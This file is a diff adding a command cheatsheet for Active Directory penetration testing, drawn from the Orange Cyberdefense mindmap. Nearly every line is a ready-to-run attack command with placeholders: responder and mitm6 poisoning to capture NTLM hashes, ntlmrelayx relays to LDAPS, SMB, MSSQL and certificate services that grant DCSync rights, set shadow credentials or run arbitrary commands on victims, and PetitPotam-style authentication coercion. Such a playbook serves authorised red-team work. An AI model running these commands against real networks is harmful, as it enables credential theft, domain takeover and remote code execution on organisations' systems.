@@ -1,0 +1,80 @@
+% ad, coercion, relay, ntlm
+@ vars-common
+
+; Source: Orange Cyberdefense AD mindmap (Poisoning / MITM / Relay columns).
+; https://orange-cyberdefense.github.io/ocd-mindmaps/
+
+$ relay_file: echo relay-list.txt
+
+; ---- Poisoning / MITM (capture net-NTLM hashes) ----
+; responder/mitm6 are NOT installed here. Install when needed:
+;   pipx install responder   (or apt install responder)
+;   pipx install mitm6
+
+# responder: poison LLMNR/NBT-NS/mDNS on an interface
+sudo responder -I <interface>
+
+# responder: analyze mode (listen, don't poison)
+sudo responder -I <interface> -A
+
+# mitm6: DHCPv6 + rogue DNS takeover
+sudo mitm6 -d <domain>
+
+; ---- Find relay targets ----
+
+# find SMB hosts without signing (relay candidates)
+nxc smb <ip_range> --gen-relay-list <relay_file>
+
+# check if LDAP signing / channel binding is enforced
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M ntlmsign
+
+; ---- NTLM relay (ntlmrelayx) ----
+
+# relay SMB -> LDAPS, add computer + RBCD (needs MachineAccountQuota)
+ntlmrelayx.py -t ldaps://<dc_ip> -smb2support --remove-mic --delegate-access
+
+# relay SMB -> LDAPS, set shadow credentials on the victim
+ntlmrelayx.py -t ldaps://<dc_ip> -smb2support --remove-mic --shadow-credentials --shadow-target '<target>$'
+
+# relay SMB -> LDAPS, escalate a user (grant DCSync)
+ntlmrelayx.py -t ldaps://<dc_ip> -smb2support --remove-mic --escalate-user '<user>'
+
+# relay SMB -> SMB on unsigned targets, open SOCKS
+ntlmrelayx.py -tf <relay_file> -smb2support -socks
+
+# relay SMB -> MSSQL, open SOCKS
+ntlmrelayx.py -t mssql://<ip> -smb2support -socks
+
+# relay to ADCS web enrollment (ESC8) for a cert
+ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
+
+# relay to ADCS over RPC (ESC11)
+ntlmrelayx.py -t rpc://<ca_ip> -smb2support -rpc-mode ICPR -icpr-ca-name '<ca_name>'
+
+# relay SMB -> LDAP, drop into an interactive LDAP shell (nc 127.0.0.1 11000)
+ntlmrelayx.py -t ldap://<dc_ip> -smb2support --remove-mic -i
+
+# relay over IPv6 (pairs with mitm6), keep relaying after first success
+ntlmrelayx.py -6 -wh <attacker_ip> -t ldaps://<dc_ip> -smb2support --keep-relaying
+
+# relay and auto-run a command on the target when a session lands
+ntlmrelayx.py -tf <relay_file> -smb2support -c '<command>'
+
+; ---- Coerce authentication (trigger the relay) ----
+; nxc coerce_plus is installed and does PetitPotam/DFSCoerce/PrinterBug/MSEven/
+; ShadowCoerce in one module — prefer it. Standalone tools below are optional
+; clones (run `python3 /path/to/clone/<Tool>.py`), not on PATH here.
+
+# nxc: fire all coercion methods at a target
+nxc smb <target> -u '<user>' -p '<password>' -M coerce_plus -o LISTENER=<attacker_ip>
+
+# nxc: just check which coercion methods the target is vulnerable to
+nxc smb <target> -u '<user>' -p '<password>' -M coerce_plus
+
+# nxc: force a single method (Petitpotam/DFSCoerce/ShadowCoerce/Printerbug/MSEven)
+nxc smb <target> -u '<user>' -p '<password>' -M coerce_plus -o LISTENER=<attacker_ip> METHOD=PetitPotam
+
+; ---- Use the SOCKS relay sessions ----
+
+# list/use ntlmrelayx socks sessions, then e.g.:
+proxychains -q smbexec.py -no-pass '<domain>/<user>@<target>'
